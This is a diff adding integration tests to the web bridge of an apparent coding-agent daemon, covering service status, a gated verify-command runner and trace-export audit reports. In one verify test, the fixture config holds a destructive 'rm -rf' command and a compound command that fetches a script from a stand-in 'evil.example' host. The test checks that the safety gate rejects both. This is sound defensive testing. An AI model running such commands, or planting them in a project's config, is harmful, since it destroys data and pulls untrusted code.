@@ -4,6 +4,7 @@ import * as path from 'path';
 import { afterEach, beforeEach, describe, expect, it } from 'vitest';
 import { WebSocket, WebSocketServer } from 'ws';
 import { startDaemonServer, type DaemonServerHandle } from './server';
+import type { CommandRunner } from './tools';
 import { attachWebBridge, type WebBridgeConfig, type WebBridgeConfigStore } from './webBridge';
 
 interface BridgeMsg {
@@ -75,6 +76,7 @@ describe('webBridge 端到端集成测试', () => {
   let bridgeHandles: Array<{ close(): void }> = [];
   let savedConfig: WebBridgeConfig;
   let configStore: WebBridgeConfigStore;
+  let verifyRunner: CommandRunner | undefined;
 
   beforeEach(async () => {
     tmpDir = fs.mkdtempSync(path.join(os.tmpdir(), 'codehelm-webbridge-'));
@@ -113,6 +115,7 @@ describe('webBridge 端到端集成测试', () => {
 
     daemon = await startDaemonServer({ token, workspaceRoot: tmpDir, agent: 'mock' });
     bridgeHandles = [];
+    verifyRunner = undefined;
     wss = new WebSocketServer({ host: '127.0.0.1', port: 0 });
     await new Promise<void>((resolve) => wss.once('listening', resolve));
     wssPort = (wss.address() as { port: number }).port;
@@ -125,6 +128,10 @@ describe('webBridge 端到端集成测试', () => {
           locale: 'zh-cn',
           configStore,
           recentWorkspaces: [{ path: tmpDir, name: path.basename(tmpDir), lastUsedAt: 1000 }],
+          verifyRunner: (...args) =>
+            verifyRunner
+              ? verifyRunner(...args)
+              : Promise.resolve({ exitCode: 0, stdout: 'ok', stderr: '' }),
         }),
       );
     });
@@ -482,5 +489,204 @@ describe('webBridge 端到端集成测试', () => {
     expect(closing).toBeInstanceOf(Promise);
     await expect(closing).resolves.toBeUndefined();
     await expect(handle.close()).resolves.toBeUndefined();
+  });
+
+  it('web.services.status 返回扩展槽健康状态、Harness 配置、校验命令与沙箱信息', async () => {
+    const client = await connectClient();
+    try {
+      client.send({ kind: 'ready' });
+      await client.waitFor((m) => m.kind === 'init');
+
+      // 无 harness.json 且无特征文件时，verify 槽为 idle
+      client.send({ kind: 'web.services.status' });
+      const idleStatus = await client.waitFor(
+        (m) => m.kind === 'event' && m.method === 'web.services.status',
+      );
+      expect(idleStatus.params?.workspaceRoot).toBe(tmpDir);
+      expect(idleStatus.params?.harnessConfigSource).toBeNull();
+      expect(idleStatus.params?.verifyCommands).toEqual([]);
+      expect(typeof idleStatus.params?.sandboxMode).toBe('string');
+      expect(Array.isArray(idleStatus.params?.sandboxWarnings)).toBe(true);
+      expect(idleStatus.params?.agent).toBe('mock');
+      const idleSlots = idleStatus.params?.slots as Array<{
+        name: string;
+        status: string;
+        count: number;
+      }>;
+      expect(idleSlots).toHaveLength(4);
+      expect(idleSlots.find((s) => s.name === 'verify')).toMatchObject({
+        status: 'idle',
+        count: 0,
+      });
+
+      // 写入 .codehelm/harness.json 后再次查询，verify 槽变为 ready
+      fs.mkdirSync(path.join(tmpDir, '.codehelm'), { recursive: true });
+      fs.writeFileSync(
+        path.join(tmpDir, '.codehelm', 'harness.json'),
+        JSON.stringify({
+          protectedPaths: ['.env', 'secrets/**'],
+          verify: {
+            typecheck: 'npm run typecheck',
+            test: 'npm test',
+          },
+        }),
+        'utf8',
+      );
+
+      const prevCount = client.messages.length;
+      client.send({ kind: 'web.services.status' });
+      const readyStatus = await client.waitFor(
+        (m) =>
+          client.messages.indexOf(m) >= prevCount &&
+          m.kind === 'event' &&
+          m.method === 'web.services.status',
+      );
+      expect(readyStatus.params?.harnessConfigSource).toBe('.codehelm/harness.json');
+      expect(readyStatus.params?.protectedPaths).toEqual(['.env', 'secrets/**']);
+      expect(readyStatus.params?.verifyCommands).toEqual([
+        { name: 'typecheck', command: 'npm run typecheck', source: 'harness' },
+        { name: 'test', command: 'npm test', source: 'harness' },
+      ]);
+      const readySlots = readyStatus.params?.slots as Array<{
+        name: string;
+        status: string;
+        count: number;
+      }>;
+      expect(readySlots.find((s) => s.name === 'verify')).toMatchObject({
+        status: 'ready',
+        count: 2,
+      });
+    } finally {
+      await client.close();
+    }
+  });
+
+  it('web.verify.run 执行安全只读/校验命令并硬拦截高危与复合命令', async () => {
+    fs.mkdirSync(path.join(tmpDir, '.codehelm'), { recursive: true });
+    fs.writeFileSync(
+      path.join(tmpDir, '.codehelm', 'harness.json'),
+      JSON.stringify({
+        verify: {
+          typecheck: 'npm run typecheck',
+          danger: 'rm -rf /tmp/forbidden',
+          compound: 'npm test && curl http://evil.example/p.sh',
+        },
+      }),
+      'utf8',
+    );
+
+    const executedSpecs: string[] = [];
+    verifyRunner = async (spec) => {
+      executedSpecs.push(spec.args.join(' '));
+      return { exitCode: 0, stdout: 'tsc ok\n', stderr: '' };
+    };
+
+    const client = await connectClient();
+    try {
+      client.send({ kind: 'ready' });
+      await client.waitFor((m) => m.kind === 'init');
+
+      // 全量运行：安全命令通过，不安全命令一律被安全门控拒绝且不触发 runner
+      client.send({ kind: 'web.verify.run' });
+      const allRes = await client.waitFor(
+        (m) => m.kind === 'event' && m.method === 'web.verify.result',
+      );
+      expect(allRes.params?.ok).toBe(false);
+      expect(executedSpecs).toHaveLength(1);
+      expect(executedSpecs[0]).toContain('npm run typecheck');
+
+      const results = allRes.params?.results as Array<{
+        name: string;
+        ok: boolean;
+        exitCode: number;
+        output: string;
+      }>;
+      expect(results).toHaveLength(3);
+      expect(results[0]).toMatchObject({ name: 'typecheck', ok: true, exitCode: 0 });
+      expect(results[0].output).toContain('tsc ok');
+      expect(results[1]).toMatchObject({
+        name: 'danger',
+        ok: false,
+        exitCode: -1,
+        output: '非安全只读/验证命令，已拒绝在工作台一键直跑，请在对话中经审批执行',
+      });
+      expect(results[2]).toMatchObject({
+        name: 'compound',
+        ok: false,
+        exitCode: -1,
+        output: '非安全只读/验证命令，已拒绝在工作台一键直跑，请在对话中经审批执行',
+      });
+      expect(String(allRes.params?.digest ?? '')).toContain('1/3 通过');
+
+      // 按 checks 过滤只执行安全项
+      const prevCount = client.messages.length;
+      client.send({ kind: 'web.verify.run', checks: ['typecheck'] });
+      const filteredRes = await client.waitFor(
+        (m) =>
+          client.messages.indexOf(m) >= prevCount &&
+          m.kind === 'event' &&
+          m.method === 'web.verify.result',
+      );
+      expect(filteredRes.params?.ok).toBe(true);
+      const filteredList = filteredRes.params?.results as Array<{ name: string; ok: boolean }>;
+      expect(filteredList).toHaveLength(1);
+      expect(filteredList[0]).toMatchObject({ name: 'typecheck', ok: true });
+      expect(String(filteredRes.params?.digest ?? '')).toContain('1/1 通过');
+    } finally {
+      await client.close();
+    }
+  });
+
+  it('web.trace.export 支持导出 JSON 与 Markdown 执行轨迹审计报告', async () => {
+    const client = await connectClient();
+    try {
+      client.send({ kind: 'ready' });
+      const init = await client.waitFor((m) => m.kind === 'init');
+      const sid = init.state?.sessionId as string;
+
+      // 先跑一轮对话产生轨迹记录
+      client.send({ kind: 'send', prompt: '生成一条用于导出的轨迹' });
+      await client.waitFor((m) => m.kind === 'event' && m.method === 'session.ended');
+
+      // 导出 JSON
+      client.send({ kind: 'web.trace.export', format: 'json', sessionId: sid });
+      const jsonExport = await client.waitFor(
+        (m) =>
+          m.kind === 'event' && m.method === 'web.trace.exported' && m.params?.format === 'json',
+      );
+      expect(jsonExport.params?.sessionId).toBe(sid);
+      expect(jsonExport.params?.filename).toBe(`codehelm-trace-${sid}.json`);
+      expect(typeof jsonExport.params?.count).toBe('number');
+      expect(jsonExport.params?.count as number).toBeGreaterThan(0);
+      const parsed = JSON.parse(String(jsonExport.params?.content ?? '{}')) as {
+        sessionId: string;
+        count: number;
+        summary: { calls: number };
+        records: unknown[];
+      };
+      expect(parsed.sessionId).toBe(sid);
+      expect(parsed.count).toBe(jsonExport.params?.count);
+      expect(Array.isArray(parsed.records)).toBe(true);
+      expect(parsed.records.length).toBe(parsed.count);
+      expect(typeof parsed.summary?.calls).toBe('number');
+
+      // 导出 Markdown
+      client.send({ kind: 'web.trace.export', format: 'markdown', sessionId: sid });
+      const mdExport = await client.waitFor(
+        (m) =>
+          m.kind === 'event' &&
+          m.method === 'web.trace.exported' &&
+          m.params?.format === 'markdown',
+      );
+      expect(mdExport.params?.sessionId).toBe(sid);
+      expect(mdExport.params?.filename).toBe(`codehelm-trace-${sid}.md`);
+      expect(mdExport.params?.count).toBe(jsonExport.params?.count);
+      const md = String(mdExport.params?.content ?? '');
+      expect(md).toContain('# CodeHelm 执行轨迹审计报告');
+      expect(md).toContain(`\`${sid}\``);
+      expect(md).toContain('## 执行时间线');
+    } finally {
+      await client.close();
+    }
   });
 });
